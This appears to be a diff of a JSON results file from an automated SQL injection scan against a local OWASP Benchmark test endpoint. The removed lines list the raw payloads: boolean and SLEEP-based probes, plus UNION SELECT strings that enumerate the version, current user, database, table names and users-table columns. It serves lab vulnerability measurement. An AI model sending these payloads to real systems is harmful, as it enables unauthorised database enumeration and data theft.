-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20AND%20SLEEP%282.5%29--%20-"
-      },
-      "request_index": 6,
-      "response": {
-        "body_byte_length": 6802,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "e4b9389e1cae5403d9bab18b686d3794d02b70b9bd2242d117bb9a789d771cdc",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 46,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+AND+SLEEP%282.5%29--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+AND+SLEEP%282.5%29--+-",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
+      "request_index": 7,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.union.dump"
       ],
-      "injected_parameter_value": "' UNION SELECT @@version,NULL,NULL,NULL-- -",
       "probe_links": [
         6
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20%40%40version%2CNULL%2CNULL%2CNULL--%20-"
-      },
-      "request_index": 7,
-      "response": {
-        "body_byte_length": 6711,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "01ee0c1492bd85b17166a538a68e2775ac8cc25ba03881901d29be653767afaf",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 48,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+%40%40version%2CNULL%2CNULL%2CNULL--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+%40%40version%2CNULL%2CNULL%2CNULL--+-",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
-      "candidate_ids": [],
-      "injected_parameter_value": "' UNION SELECT NULL,NULL,NULL,NULL",
-      "probe_links": [],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20NULL%2CNULL%2CNULL%2CNULL"
-      },
       "request_index": 8,
-      "response": {
-        "body_byte_length": 6724,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "7a80faa6c253865831c8712e4d8e88546d13146a3aea374af58c4605dd36efb6",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 45,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "derived_control"
+      "role": "derived_control",
+      "candidate_ids": [],
+      "probe_links": []
     },
     {
+      "request_index": 9,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.union.user"
       ],
-      "injected_parameter_value": "' UNION SELECT CURRENT_USER(),NULL,NULL,NULL-- -",
       "probe_links": [
         7
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20CURRENT_USER%28%29%2CNULL%2CNULL%2CNULL--%20-"
-      },
-      "request_index": 9,
-      "response": {
-        "body_byte_length": 6746,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "66994d8632bfa6fcfad7b14617e46898f3c715e8b3c19444f7e7260ffea6c392",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 50,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+CURRENT_USER%28%29%2CNULL%2CNULL%2CNULL--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+CURRENT_USER%28%29%2CNULL%2CNULL%2CNULL--+-",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
-      "candidate_ids": [],
-      "injected_parameter_value": "' UNION SELECT NULL,NULL,NULL,NULL",
-      "probe_links": [],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20NULL%2CNULL%2CNULL%2CNULL"
-      },
       "request_index": 10,
-      "response": {
-        "body_byte_length": 6724,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "7a80faa6c253865831c8712e4d8e88546d13146a3aea374af58c4605dd36efb6",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 50,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "derived_control"
+      "role": "derived_control",
+      "candidate_ids": [],
+      "probe_links": []
     },
     {
+      "request_index": 11,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.union.database"
       ],
-      "injected_parameter_value": "' UNION SELECT DATABASE(),NULL,NULL,NULL-- -",
       "probe_links": [
         8
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20DATABASE%28%29%2CNULL%2CNULL%2CNULL--%20-"
-      },
-      "request_index": 11,
-      "response": {
-        "body_byte_length": 6774,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "dcac5141600430e1bb6a1342301e0a9f48056537a26ba09514ae45cef2622c6d",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 49,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+DATABASE%28%29%2CNULL%2CNULL%2CNULL--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+DATABASE%28%29%2CNULL%2CNULL%2CNULL--+-",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
-      "candidate_ids": [],
-      "injected_parameter_value": "' UNION SELECT NULL,NULL,NULL,NULL",
-      "probe_links": [],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20NULL%2CNULL%2CNULL%2CNULL"
-      },
       "request_index": 12,
-      "response": {
-        "body_byte_length": 6724,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "7a80faa6c253865831c8712e4d8e88546d13146a3aea374af58c4605dd36efb6",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 46,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "derived_control"
+      "role": "derived_control",
+      "candidate_ids": [],
+      "probe_links": []
     },
     {
+      "request_index": 13,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.union.tables"
       ],
-      "injected_parameter_value": "' UNION SELECT (SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=DATABASE()),NULL,NULL,NULL-- -",
       "probe_links": [
         9
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20%28SELECT%20GROUP_CONCAT%28table_name%29%20FROM%20information_schema.tables%20WHERE%20table_schema%3DDATABASE%28%29%29%2CNULL%2CNULL%2CNULL--%20-"
-      },
-      "request_index": 13,
-      "response": {
-        "body_byte_length": 7026,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "3e42ae9dd2734b3f58b6df58551da4415e7ed4e1066ae2bf51ce158967fa5a6a",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 65,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+%28SELECT+GROUP_CONCAT%28table_name%29+FROM+information_schema.tables+WHERE+table_schema%3DDATABASE%28%29%29%2CNULL%2CNULL%2CNULL--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+%28SELECT+GROUP_CONCAT%28table_name%29+FROM+information_schema.tables+WHERE+table_schema%3DDATABASE%28%29%29%2CNULL%2CNULL%2CNULL--+-",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
-      "candidate_ids": [],
-      "injected_parameter_value": "' UNION SELECT NULL,NULL,NULL,NULL",
-      "probe_links": [],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20NULL%2CNULL%2CNULL%2CNULL"
-      },
       "request_index": 14,
-      "response": {
-        "body_byte_length": 6724,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "7a80faa6c253865831c8712e4d8e88546d13146a3aea374af58c4605dd36efb6",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 84,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "derived_control"
+      "role": "derived_control",
+      "candidate_ids": [],
+      "probe_links": []
     },
     {
+      "request_index": 15,
+      "role": "generated_candidate",
       "candidate_ids": [
         "sqli.union.columns"
       ],
-      "injected_parameter_value": "' UNION SELECT (SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name=CHAR(117,115,101,114,115)),NULL,NULL,NULL-- -",
       "probe_links": [
         10
-      ],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20%28SELECT%20GROUP_CONCAT%28column_name%29%20FROM%20information_schema.columns%20WHERE%20table_name%3DCHAR%28117%2C115%2C101%2C114%2C115%29%29%2CNULL%2CNULL%2CNULL--%20-"
-      },
-      "request_index": 15,
-      "response": {
-        "body_byte_length": 7056,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "132ec39805aa3f4dd57fbf1a2ae26fc0cff5a249f2a95ff04aacef7c77509a28",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 80,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+%28SELECT+GROUP_CONCAT%28column_name%29+FROM+information_schema.columns+WHERE+table_name%3DCHAR%28117%2C115%2C101%2C114%2C115%29%29%2CNULL%2CNULL%2CNULL--+-",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+%28SELECT+GROUP_CONCAT%28column_name%29+FROM+information_schema.columns+WHERE+table_name%3DCHAR%28117%2C115%2C101%2C114%2C115%29%29%2CNULL%2CNULL%2CNULL--+-",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "generated_candidate"
+      ]
     },
     {
-      "candidate_ids": [],
-      "injected_parameter_value": "' UNION SELECT NULL,NULL,NULL,NULL",
-      "probe_links": [],
-      "request": {
-        "body": null,
-        "body_base64": null,
-        "headers": {},
-        "intent_scope": [
-          "https://localhost:8443"
-        ],
-        "json_body": null,
-        "lab_tls_ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-        "max_bytes": 262144,
-        "method": "GET",
-        "retries": 0,
-        "run_scope": [
-          "https://localhost:8443"
-        ],
-        "timeout": 10.0,
-        "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27%20UNION%20SELECT%20NULL%2CNULL%2CNULL%2CNULL"
-      },
       "request_index": 16,
-      "response": {
-        "body_byte_length": 6724,
-        "body_excerpt": "<!doctype html><html lang=\"en\"><head><title>HTTP Status 500 \u2013 Internal Server Error</title><style type=\"text/css\">body {font-family:Tahoma,Arial,sans-serif;} h1, h2, h3, b {color:white;background-color:#525D76;} h1 {font-size:22px;} h2 {font-size:16px;} h3 {font-size:14px;} p {font-size:12px;} a {color:black;} .line {height:1px;background-color:#525D76;border:none;}</style></head><body><h1>HTTP St",
-        "body_sha256": "7a80faa6c253865831c8712e4d8e88546d13146a3aea374af58c4605dd36efb6",
-        "content_type": "text/html;charset=utf-8",
-        "elapsed_ms": 50,
-        "final_method": "GET",
-        "final_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "redirect_chain": [],
-        "request_url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026?BenchmarkTest00026=%27+UNION+SELECT+NULL%2CNULL%2CNULL%2CNULL",
-        "retries_used": 0,
-        "status": 500,
-        "truncated": false,
-        "waf_blocked": false
-      },
-      "role": "derived_control"
+      "role": "derived_control",
+      "candidate_ids": [],
+      "probe_links": []
     }
   ],
-  "schema_version": "1.0.0",
-  "status": "completed",
-  "target": {
-    "intent_scope": [
-      "https://localhost:8443"
-    ],
-    "run_scope": [
-      "https://localhost:8443"
-    ],
-    "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026"
-  },
-  "tls": {
-    "ca_file": "/tmp/lasr-owasp-tls/ca-bundle.pem",
-    "ca_sha256": "1de95c385cb7d54aea41c301b15e73cc727282abc3982dbcd406457e06e3fd5a",
-    "verification_disabled": false
-  },
-  "unclassified": [],
-  "valid_measurement": true,
-  "validation": {
-    "all_requests_forwarded_lab_ca": true,
-    "all_requests_have_frozen_run_and_intent_scope": true,
-    "all_requests_https_loopback": true,
-    "all_returned_probes_linked_to_real_requests": true,
-    "confirmed_matches_findings": true,
-    "finding_count_matches": true,
-    "generator_call_is_builtin_sqli": true,
-    "one_baseline_plus_candidates_observed": true,
-    "probe_cap_respected": true
+  "observation_summary": {
+    "time_or_union_findings": []
   },
   "verifier_result": {
-    "_untrusted": true,
-    "confidence": "medium",
     "confirmed": true,
+    "confidence": "medium",
     "cwe_ids": [
       "CWE-89"
     ],
     "dbms": "mysql",
     "finding_count": 1,
-    "findings": [
-      {
-        "check": "sqli_error_based",
-        "confirmed": true,
-        "cvss": {
-          "base_score": 9.8,
-          "basis": "template-confirmed",
-          "severity": "Critical",
-          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
-        },
-        "cwe": [
-          "CWE-89"
-        ],
-        "dbms": "mysql",
-        "detail": "DBMS error signature for \"'\": SQLException",
-        "owasp_top10": [
-          "A03"
-        ],
-        "payload": "'",
-        "severity": "high",
-        "taxonomy": {
-          "cwe": [
-            {
-              "id": "CWE-89",
-              "name": "Improper Neutralization of Special Elements used in an SQL Command (SQL Injection)"
-            }
-          ],
-          "owasp": [
-            {
-              "id": "A03",
-              "name": "Injection",
-              "year": 2021
-            }
-          ],
-          "wstg": [
-            "WSTG-INPV-05"
-          ]
-        },
-        "wstg": [
-          "WSTG-INPV-05"
-        ]
-      }
-    ],
     "inject_in": "query",
-    "marker": "lasr87e69f4b",
     "mode": "sqli",
     "parameter": "BenchmarkTest00026",
-    "probes": [
-      {
-        "body_bytes": 6675,
-        "elapsed_ms": 71,
-        "payload": "'",
-        "probe": "sqli.error.0",
-        "signal": "sql_error_signature",
-        "status": 500
-      },
-      {
-        "body_bytes": 19,
-        "elapsed_ms": 39,
-        "payload": "' AND '1'='1'-- -",
-        "probe": "sqli.boolean.true",
-        "status": 200
-      },
-      {
-        "body_bytes": 19,
-        "elapsed_ms": 47,
-        "payload": "' AND '1'='2'-- -",
-        "probe": "sqli.boolean.false",
-        "status": 200
-      },
-      {
-        "body_bytes": 19,
-        "elapsed_ms": 29,
-        "payload": "1 AND 1=1-- -",
-        "probe": "sqli.boolean.num.true",
-        "status": 200
-      },
-      {
-        "body_bytes": 19,
-        "elapsed_ms": 37,
-        "payload": "1 AND 1=2-- -",
-        "probe": "sqli.boolean.num.false",
-        "status": 200
-      },
-      {
-        "body_bytes": 6802,
-        "delta_ms": -6,
-        "elapsed_ms": 46,
-        "payload": "' AND SLEEP(2.5)-- -",
-        "probe": "sqli.time",
-        "status": 500,
-        "threshold_ms": 1500
-      },
-      {
-        "body_bytes": 6711,
-        "elapsed_ms": 48,
-        "payload": "' UNION SELECT @@version,NULL,NULL,NULL-- -",
-        "probe": "sqli.union.dump",
-        "status": 500
-      },
-      {
-        "body_bytes": 6746,
-        "elapsed_ms": 50,
-        "payload": "' UNION SELECT CURRENT_USER(),NULL,NULL,NULL-- -",
-        "probe": "sqli.union.user",
-        "status": 500
-      },
-      {
-        "body_bytes": 6774,
-        "elapsed_ms": 49,
-        "payload": "' UNION SELECT DATABASE(),NULL,NULL,NULL-- -",
-        "probe": "sqli.union.database",
-        "status": 500
-      },
-      {
-        "body_bytes": 7026,
-        "elapsed_ms": 65,
-        "payload": "' UNION SELECT (SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=DATABASE()),NULL,NULL,NULL-- -",
-        "probe": "sqli.union.tables",
-        "status": 500
-      },
-      {
-        "body_bytes": 7056,
-        "elapsed_ms": 80,
-        "payload": "' UNION SELECT (SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name=CHAR(117,115,101,114,115)),NULL,NULL,NULL-- -",
-        "probe": "sqli.union.columns",
-        "status": 500
-      }
-    ],
     "signals": [
       "error_based"
     ],
     "url": "https://localhost:8443/benchmark/sqli-00/BenchmarkTest00026"
-  }
+  },
+  "omitted": [
+    "raw payloads and SQL bodies",
+    "raw findings, probes, and response bodies",
+    "raw invocation, request-chain requests/responses, and container command output"
+  ]
 }
